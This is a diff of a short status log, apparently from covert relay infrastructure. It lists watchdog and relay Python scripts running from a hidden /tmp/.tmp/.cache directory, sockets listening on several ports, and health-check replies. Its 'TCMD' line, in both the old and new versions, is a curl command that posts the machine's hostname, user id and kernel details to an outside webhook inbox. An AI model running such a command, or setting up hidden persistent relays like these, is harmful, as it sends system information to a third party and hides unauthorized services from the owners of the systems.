@@ -1,18 +1,18 @@
-TS Sat Jan  2 05:49:40 2027
+TS Sat Jan  2 05:51:51 2027
 RELAY 98e592c190bdc7314e04ada06dce7a30735098272ef3d1c6ebac71c9b96f2b7a 27670
-TCMD 07a6b3117f556056c37a91ffc4daab19485bd6ba934f0e333e4044e390815af0 100 Sat Jan  2 05:49:27 2027 curl -s -m 8 -X POST -d "$(hostname);$(id);$(uname -a)" https://api.webhookinbox.com/i/obs9c4e2b/in/
-PS  2372  7-05:31:58 python relay.py 80
-PS  3432  2-05:08:18 bash /tmp/.tmp/.cache-9rprov-relay/shim_watchdog.sh
-PS  7641       44:59 bash /tmp/.tmp/.cache-9rprov-relay/relay_watchdog.sh
-PS 11138  2-06:35:55 python2.7 relay443_shim.py 443
-PS 21709  2-06:12:43 python2.7 /tmp/.tmp/.cache-9rprov-relay/wbx_post_proxy.py 2223
-PS 27155    02:45:27 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch.py
-PS 28221  2-02:14:21 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch2.py
-PS 29793    02:43:21 python2.7 /tmp/.tmp/.cache-9rprov-relay/relay.py 18090
+TCMD 07a6b3117f556056c37a91ffc4daab19485bd6ba934f0e333e4044e390815af0 100 Sat Jan  2 05:51:39 2027 curl -s -m 8 -X POST -d "$(hostname);$(id);$(uname -a)" https://api.webhookinbox.com/i/obs9c4e2b/in/
+PS  2372  7-05:34:09 python relay.py 80
+PS  3432  2-05:10:29 bash /tmp/.tmp/.cache-9rprov-relay/shim_watchdog.sh
+PS  7641       47:10 bash /tmp/.tmp/.cache-9rprov-relay/relay_watchdog.sh
+PS 11138  2-06:38:06 python2.7 relay443_shim.py 443
+PS 21709  2-06:14:54 python2.7 /tmp/.tmp/.cache-9rprov-relay/wbx_post_proxy.py 2223
+PS 27155    02:47:38 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch.py
+PS 28221  2-02:16:32 python2.7 /tmp/.tmp/.cache-9rprov-relay/hit_watch2.py
+PS 29793    02:45:32 python2.7 /tmp/.tmp/.cache-9rprov-relay/relay.py 18090
 SS LISTEN     0      5            *:18090                    *:*                   users:(("python2.7",pid=29793,fd=4))
 SS LISTEN     0      5            *:443                      *:*                   users:(("python2.7",pid=11138,fd=3))
-V4S 200 {"src": "file", "cmdlen": 100, "v4": true, "ts": "2027-01-02T05:49:40Z", "port": 18090}
-HL 200 {"ok": true, "ts": "2027-01-02T05:49:40Z", "port": 18090}
+V4S 200 {"src": "file", "cmdlen": 100, "v4": true, "ts": "2027-01-02T05:51:52Z", "port": 18090}
+HL 200 {"ok": true, "ts": "2027-01-02T05:51:52Z", "port": 18090}
 CAPLINES 5960
 CAPJ 5959
 NEWN 3
